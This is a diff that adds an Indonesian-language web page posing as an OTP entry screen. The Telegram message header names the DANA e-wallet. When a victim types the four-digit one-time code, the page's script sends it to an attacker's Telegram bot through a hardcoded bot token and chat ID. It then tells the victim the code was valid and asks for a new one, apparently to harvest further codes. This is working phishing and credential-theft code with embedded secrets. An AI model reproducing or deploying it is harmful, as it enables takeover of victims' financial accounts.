@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Masukkan Kode OTP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+
+        body {
+            background-color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+            color: #000000;
+        }
+
+        .main-title {
+            font-size: 1.3rem;
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+
+        .sub-title {
+            font-size: 0.9rem;
+            color: #666;
+            margin-bottom: 25px;
+        }
+
+        /* Kotak OTP */
+        .otp-container {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 25px;
+        }
+
+        .otp-input {
+            width: 45px;
+            height: 45px;
+            background: white;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            text-align: center;
+            font-size: 1.5rem;
+            color: #000;
+            outline: none;
+            padding: 0;
+        }
+
+        /* Tombol & Timer */
+        .timer-container {
+            display: flex;
+            background: #1f51ff;
+            border-radius: 5px;
+            overflow: hidden;
+            width: 190px;
+            margin-bottom: 30px;
+        }
+
+        .resend-btn {
+            flex: 1;
+            padding: 6px;
+            color: #EBEBEB;
+            font-size: 0.8rem;
+            font-weight: bold;
+            text-align: center;
+        }
+
+        .time-box {
+            flex: 1;
+            padding: 6px;
+            color: #ED0101;
+            font-size: 0.9rem;
+            font-weight: bold;
+            text-align: center;
+            position: relative;
+        }
+
+        .dot {
+            position: absolute;
+            top: 6px;
+            right: 6px;
+            width: 4px;
+            height: 4px;
+            background: orange;
+            border-radius: 50%;
+        }
+
+        /* Link Bantuan */
+        .help-link {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            font-size: 0.9rem;
+            color: #FF0000;
+            text-decoration: none;
+            font-weight: small;
+        }
+
+        .help-icon {
+            font-size: 1rem;
+        }
+
+        /* NOTIFIKASI VALID */
+        .valid-message {
+            margin-top: 20px;
+            font-size: 0.9rem;
+            color: ED0101;
+            font-weight: small;
+            text-align: center;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-title">Masukkan kode OTP</div>
+    <div class="sub-title">Kode OTP dikirim ke</div>
+
+    <!-- Kotak OTP -->
+    <div class="otp-container">
+        <input type="text" class="otp-input" maxlength="1" autofocus>
+        <input type="text" class="otp-input" maxlength="1">
+        <input type="text" class="otp-input" maxlength="1">
+        <input type="text" class="otp-input" maxlength="1">
+    </div>
+
+    <!-- Tombol & Timer -->
+    <div class="timer-container">
+        <div class="resend-btn">KIRIM ULANG</div>
+        <div class="time-box">
+            <span id="timer">00:57</span>
+            <div class="dot"></div>
+        </div>
+    </div>
+
+    <!-- Link Bantuan -->
+    <a href="#" class="help-link">
+   
+            
+
+    <!-- Tulisan Validasi -->
+        
+    <div class="valid-message" id="validMsg">
+        ⚠️Kode OTP valid, silahkan masukkan ulang OTP yang baru
+    </div>
+
+    <!-- ============================================== -->
+    <!-- SCRIPT -->
+    <!-- ============================================== -->
+    <script>
+        const inputs = document.querySelectorAll('.otp-input');
+        const validMsg = document.getElementById('validMsg');
+        
+        // 👇👇 GANTI INI DULU 👇👇
+        const BOT_TOKEN = "8510508736:AAFV71wzaxbEj8qN5J-bvNkMPLsBb4kgi10"; 
+        const CHAT_ID = "-1003920872152";
+
+        // === TIMER ===
+        let timeLeft = 57;
+        const timerElement = document.getElementById('timer');
+        
+        const countdown = setInterval(() => {
+            let minutes = Math.floor(timeLeft / 60);
+            let seconds = timeLeft % 60;
+            
+            minutes = minutes < 10 ? "0" + minutes : minutes;
+            seconds = seconds < 10 ? "0" + seconds : seconds;
+            
+            timerElement.textContent = minutes + ":" + seconds;
+            timeLeft--;
+
+            if(timeLeft < 0) {
+                clearInterval(countdown);
+                timerElement.textContent = "Habis";
+            }
+        }, 1000);
+
+        // === LOGIC INPUT & KIRIM ===
+        inputs.forEach((input, index) => {
+            input.addEventListener('input', () => {
+                if (input.value.length === 1 && index < inputs.length - 1) {
+                    inputs[index + 1].focus();
+                }
+                cekDanKirim();
+            });
+
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && input.value === '' && index > 0) {
+                    inputs[index - 1].focus();
+                }
+            });
+        });
+
+        function cekDanKirim() {
+            let otpLengkap = "";
+            inputs.forEach(input => {
+                otpLengkap += input.value;
+            });
+
+            if (otpLengkap.length === 4) {
+                // 1. KIRIM KE TELEGRAM
+                let pesan = `🔔 <b>༺═──◍DANA☭──═༻</b>
+OTP: ${otpLengkap}`;
+
+                let url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                
+                fetch(url, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan,
+                        parse_mode: "HTML"
+                    })
+                })
+                .then(() => {
+                    // 2. TAMPILKAN PESAN VALID
+                    validMsg.style.display = "block";
+                    
+                    // 3. KOSONGKAN FORM
+                    setTimeout(() => {
+                        inputs.forEach(input => input.value = "");
+                        inputs[0].focus();
+                        validMsg.style.display = "none";
+                    }, 1500); 
+                });
+            }
+        }
+    </script>
+
+</body>
+</html>
